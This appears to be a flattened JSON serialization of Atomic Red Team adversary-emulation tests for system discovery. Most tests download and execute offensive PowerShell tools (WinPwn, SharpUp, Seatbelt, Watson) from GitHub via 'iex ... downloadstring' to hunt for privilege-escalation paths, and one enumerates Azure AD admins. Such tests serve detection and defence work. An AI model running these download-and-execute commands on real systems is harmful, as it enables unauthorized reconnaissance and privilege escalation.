+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",12,"name"],"type":"String","value":"Show System Integrity Protection status (MacOS)"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",12,"auto_generated_guid"],"type":"String","value":"327cc050-9e99-4c8e-99b5-1d15f2fb6b96"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",12,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",12,"executor","command"],"type":"String","value":"csrutil status\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",12,"executor","name"],"type":"String","value":"sh"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",12,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",12,"supported_platforms",0],"type":"String","value":"macos"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",13],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",13,"description"],"type":"String","value":"Discover Local Privilege Escalation possibilities using winPEAS function of WinPwn"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",13,"name"],"type":"String","value":"WinPwn - winPEAS"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",13,"auto_generated_guid"],"type":"String","value":"eea1d918-825e-47dd-acc2-814d6c58c0e1"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",13,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",13,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nwinPEAS -noninteractive -consoleoutput"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",13,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",13,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",13,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",14],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",14,"description"],"type":"String","value":"Discover Local Privilege Escalation possibilities using itm4nprivesc function of WinPwn"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",14,"name"],"type":"String","value":"WinPwn - itm4nprivesc"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",14,"auto_generated_guid"],"type":"String","value":"3d256a2f-5e57-4003-8eb6-64d91b1da7ce"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",14,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",14,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nitm4nprivesc -noninteractive -consoleoutput"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",14,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",14,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",14,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15,"description"],"type":"String","value":"Powersploits privesc checks using oldchecks function of WinPwn"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15,"name"],"type":"String","value":"WinPwn - Powersploits privesc checks"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15,"auto_generated_guid"],"type":"String","value":"345cb8e4-d2de-4011-a580-619cf5a9e2d7"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15,"executor"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\noldchecks -noninteractive -consoleoutput"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15,"executor","cleanup_command"],"type":"String","value":"rm -force -recurse .\\DomainRecon -ErrorAction Ignore\nrm -force -recurse .\\Exploitation -ErrorAction Ignore\nrm -force -recurse .\\LocalPrivEsc -ErrorAction Ignore\nrm -force -recurse .\\LocalRecon -ErrorAction Ignore\nrm -force -recurse .\\Vulnerabilities -ErrorAction Ignore"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",15,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",16],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",16,"description"],"type":"String","value":"General privesc checks using the otherchecks function of WinPwn"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",16,"name"],"type":"String","value":"WinPwn - General privesc checks"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",16,"auto_generated_guid"],"type":"String","value":"5b6f39a2-6ec7-4783-a5fd-2c54a55409ed"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",16,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",16,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\notherchecks -noninteractive -consoleoutput"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",16,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",16,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",16,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",17],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",17,"description"],"type":"String","value":"Collect general computer informations via GeneralRecon function of WinPwn"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",17,"name"],"type":"String","value":"WinPwn - GeneralRecon"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",17,"auto_generated_guid"],"type":"String","value":"7804659b-fdbf-4cf6-b06a-c03e758590e8"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",17,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",17,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nGeneralrecon -consoleoutput -noninteractive"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",17,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",17,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",17,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",18],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",18,"description"],"type":"String","value":"Gathers local system information using the Morerecon function of WinPwn"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",18,"name"],"type":"String","value":"WinPwn - Morerecon"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",18,"auto_generated_guid"],"type":"String","value":"3278b2f6-f733-4875-9ef4-bfed34244f0a"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",18,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",18,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nMorerecon -noninteractive -consoleoutput"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",18,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",18,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",18,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",19],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",19,"description"],"type":"String","value":"Search for Resource-Based Constrained Delegation attack paths using RBCD-Check function of WinPwn"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",19,"name"],"type":"String","value":"WinPwn - RBCD-Check"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",19,"auto_generated_guid"],"type":"String","value":"dec6a0d8-bcaf-4c22-9d48-2aee59fb692b"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",19,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",19,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nRBCD-Check -consoleoutput -noninteractive"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",19,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",19,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",19,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",20],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",20,"description"],"type":"String","value":"PowerSharpPack - Watson searching for missing windows patches  technique via function of WinPwn"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",20,"name"],"type":"String","value":"WinPwn - PowerSharpPack - Watson searching for missing windows patches"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",20,"auto_generated_guid"],"type":"String","value":"07b18a66-6304-47d2-bad0-ef421eb2e107"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",20,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",20,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpWatson.ps1')\nInvoke-watson"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",20,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",20,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",20,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",21],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",21,"description"],"type":"String","value":"PowerSharpPack - Sharpup checking common Privesc vectors technique via function of WinPwn - Takes several minutes to complete."}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",21,"name"],"type":"String","value":"WinPwn - PowerSharpPack - Sharpup checking common Privesc vectors"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",21,"auto_generated_guid"],"type":"String","value":"efb79454-1101-4224-a4d0-30c9c8b29ffc"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",21,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",21,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpUp.ps1')\nInvoke-SharpUp -command \"audit\""}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",21,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",21,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",21,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",22],"type":"Hashtable","value":5}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",22,"description"],"type":"String","value":"PowerSharpPack - Seatbelt technique via function of WinPwn.\n\n[Seatbelt](https://github.com/GhostPack/Seatbelt) is a C# project that performs a number of security oriented host-survey \"safety checks\" relevant from both offensive and defensive security perspectives."}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",22,"name"],"type":"String","value":"WinPwn - PowerSharpPack - Seatbelt"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",22,"auto_generated_guid"],"type":"String","value":"5c16ceb4-ba3a-43d7-b848-a13c1f216d95"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",22,"executor"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",22,"executor","command"],"type":"String","value":"$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Seatbelt.ps1')\nInvoke-Seatbelt -Command \"-group=all\""}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",22,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",22,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",22,"supported_platforms",0],"type":"String","value":"windows"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23],"type":"Hashtable","value":8}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"executor"],"type":"Hashtable","value":4}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"executor","command"],"type":"String","value":"Import-Module \"PathToAtomicsFolder\\..\\ExternalPayloads\\AzureStealth.ps1\" -force      \n$Password = ConvertTo-SecureString -String \"#{password}\" -AsPlainText -Force\n$Credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList \"#{username}\", $Password\nConnect-AzAccount -Credential $Credential\nConnect-AzureAD -Credential $Credential\nScan-AzureAdmins -UseCurrentCred\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"executor","name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"executor","elevation_required"],"type":"Boolean","value":true}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"executor","cleanup_command"],"type":"String","value":"$resultstime = Get-Date -Format \"yyyyMMdd\"\n$resultsfolder = (\"Results-\" + $resultstime)\nremove-item $env:temp\\$resultsfolder -recurse -force -erroraction silentlycontinue\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"supported_platforms"],"type":"List`1","value":1}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"supported_platforms",0],"type":"String","value":"azure-ad"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"name"],"type":"String","value":"Azure Security Scan with SkyArk"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"input_arguments"],"type":"Hashtable","value":2}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"input_arguments","username"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"input_arguments","username","description"],"type":"String","value":"Azure AD username"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"input_arguments","username","type"],"type":"String","value":"string"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"input_arguments","username","default"],"type":"null","value":null}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"input_arguments","password"],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"input_arguments","password","description"],"type":"String","value":"Azure AD password"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"input_arguments","password","type"],"type":"String","value":"string"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"input_arguments","password","default"],"type":"String","value":"T1082Az"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"description"],"type":"String","value":"Upon successful execution, this test will utilize a valid read-only Azure AD user's credentials to conduct a security scan and determine what users exist in a given tenant, as well as identify any admin users. \nOnce the test is complete, a folder will be output to the temp directory that contains 3 csv files which provide info on the discovered users. \nSee https://github.com/cyberark/SkyArk \n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependency_executor_name"],"type":"String","value":"powershell"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"auto_generated_guid"],"type":"String","value":"26a18d3d-f8bc-486b-9a33-d6df5d78a594"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies"],"type":"List`1","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",0],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",0,"description"],"type":"String","value":"The SkyArk AzureStealth module must exist in PathToAtomicsFolder\\..\\ExternalPayloads.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",0,"prereq_command"],"type":"String","value":"if (test-path \"PathToAtomicsFolder\\..\\ExternalPayloads\\AzureStealth.ps1\"){exit 0} else {exit 1}\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",0,"get_prereq_command"],"type":"String","value":"New-Item -Type Directory \"PathToAtomicsFolder\\..\\ExternalPayloads\\\" -ErrorAction Ignore -Force | Out-Null\ninvoke-webrequest \"https://raw.githubusercontent.com/cyberark/SkyArk/3293ee145e95061a8980dd7b5da0030edc4da5c0/AzureStealth/AzureStealth.ps1\" -outfile \"PathToAtomicsFolder\\..\\ExternalPayloads\\AzureStealth.ps1\" -UseBasicParsing\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",1],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",1,"description"],"type":"String","value":"The AzureAD module must be installed.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",1,"prereq_command"],"type":"String","value":"try {if (Get-InstalledModule -Name AzureAD -ErrorAction SilentlyContinue) {exit 0} else {exit 1}} catch {exit 1}\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",1,"get_prereq_command"],"type":"String","value":"Install-Module -Name AzureAD -Force\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",2],"type":"Hashtable","value":3}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",2,"description"],"type":"String","value":"The Az module must be installed.\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",2,"prereq_command"],"type":"String","value":"try {if (Get-InstalledModule -Name Az -ErrorAction SilentlyContinue) {exit 0} else {exit 1}} catch {exit 1}\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",23,"dependencies",2,"get_prereq_command"],"type":"String","value":"Install-Module -Name Az -Force\n"}
+{"sha256":"227c971954b4da7bcac0ebc5b6e04644298bc7aa62a5a56df96c0904c0eb3e06","at":["atomic_tests",24],"type":"Hashtable","value":5}
